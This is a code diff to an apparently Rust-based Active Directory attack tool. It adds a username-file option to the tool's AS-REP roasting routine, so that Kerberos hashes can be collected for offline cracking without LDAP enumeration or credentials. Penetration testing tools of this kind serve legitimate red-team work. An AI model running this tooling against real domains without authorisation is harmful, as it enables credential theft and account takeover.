@@ -463,22 +463,46 @@ fn run_asrep_roast(cli: &Cli) -> anyhow::Result<()> {
         .ok_or_else(|| anyhow::anyhow!("--asrep-roast requires --domain (the Kerberos realm)"))?;
     let password = load_password(cli)?;
 
-    let accounts = discovery::ldap::discover_no_preauth_accounts(
-        dc,
-        cli.domain.as_deref(),
-        cli.base_dn.as_deref(),
-        cli.username.as_deref(),
-        password.as_deref(),
-        discovery::ldap::LdapTls {
-            ldaps: cli.ldaps,
-            insecure: cli.ldap_insecure,
-        },
-    )
-    .context("LDAP pre-auth-disabled enumeration")?;
-    info!(
-        "asrep-roast: {} account(s) with pre-auth disabled",
-        accounts.len()
-    );
+    // Targets: a supplied username list (no LDAP, no creds), else LDAP-enumerated pre-auth-disabled
+    // accounts.
+    let accounts = if let Some(list) = cli.userlist.as_deref() {
+        let text = std::fs::read_to_string(list)
+            .with_context(|| format!("reading userlist {}", list.display()))?;
+        // Strip a leading UTF-8 BOM (Windows editors / PowerShell `Set-Content -Encoding utf8`
+        // emit one). `\u{feff}` is not whitespace, so `trim()` leaves it and it would otherwise
+        // corrupt the first line (a leading comment escapes the `#` filter; a username is mangled).
+        let text = text.strip_prefix('\u{feff}').unwrap_or(&text);
+        let users: Vec<String> = text
+            .lines()
+            .map(|l| l.trim())
+            .filter(|l| !l.is_empty() && !l.starts_with('#'))
+            .map(|l| l.to_string())
+            .collect();
+        info!(
+            "asrep-roast: {} username(s) from {}",
+            users.len(),
+            list.display()
+        );
+        users
+    } else {
+        let found = discovery::ldap::discover_no_preauth_accounts(
+            dc,
+            cli.domain.as_deref(),
+            cli.base_dn.as_deref(),
+            cli.username.as_deref(),
+            password.as_deref(),
+            discovery::ldap::LdapTls {
+                ldaps: cli.ldaps,
+                insecure: cli.ldap_insecure,
+            },
+        )
+        .context("LDAP pre-auth-disabled enumeration")?;
+        info!(
+            "asrep-roast: {} account(s) with pre-auth disabled",
+            found.len()
+        );
+        found
+    };
 
     let mut hashes = Vec::new();
     for sam in &accounts {
